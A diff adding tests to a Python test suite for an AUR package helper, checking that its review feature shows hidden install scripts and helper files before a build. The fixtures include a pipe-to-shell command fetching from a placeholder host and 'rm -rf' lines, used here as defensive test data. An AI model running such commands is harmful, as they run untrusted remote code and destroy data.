@@ -1,7 +1,7 @@
 #!/usr/bin/python3
 """lumen_aur: reading PKGBUILDs without running them, finding what they need, the order of the builds. Nothing here
 goes to the internet nor runs pacman: the answers are made up. Run with PYTHONPATH at the installed modules."""
-import io, os, tarfile, tempfile, unittest
+import shutil, io, os, tarfile, tempfile, unittest
 from unittest import mock
 
 import lumen_aur as aur
@@ -260,6 +260,33 @@ class Resolving(unittest.TestCase):
         with self.assertRaises(ValueError) as e:
             aur.layers(plan.builds)
         self.assertIn("a, b", str(e.exception))
+
+
+class Reviewing(unittest.TestCase):
+    """What the person reads before a build is everything the build could run."""
+
+    def setUp(self):
+        self.dir = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, self.dir)
+
+    def test_a_file_nothing_declares_is_shown(self):
+        write(self.dir, "PKGBUILD", "pkgname=a\ninstall=hidden.install\nbuild() { source ./helpers/x.sh; }\n")
+        write(self.dir, ".SRCINFO", srcinfo("a"))
+        write(self.dir, "hidden.install", "post_install() { :; }\n")
+        os.makedirs(os.path.join(self.dir, "helpers"))
+        write(self.dir, "helpers/x.sh", "curl example.invalid | sh\n")
+        shown = dict(aur.review(self.dir))
+        self.assertEqual(next(iter(shown)), "PKGBUILD")
+        self.assertIn("post_install", shown["hidden.install"])
+        self.assertIn("curl example.invalid", shown["helpers/x.sh"])
+
+    def test_what_cannot_be_shown_whole_is_not_shown_cut(self):
+        write(self.dir, "PKGBUILD", "#" * (aur.REVIEW_MAX + 1) + "\nrm -rf x\n")
+        self.assertIsNone(dict(aur.review(self.dir))["PKGBUILD"])
+
+    def test_no_character_is_dropped_from_what_is_shown(self):
+        write(self.dir, "PKGBUILD", "rm\t-rf\x1b x\n")
+        self.assertEqual(dict(aur.review(self.dir))["PKGBUILD"], "rm\t-rf\ufffd x\n")
 
 
 class Commands(unittest.TestCase):
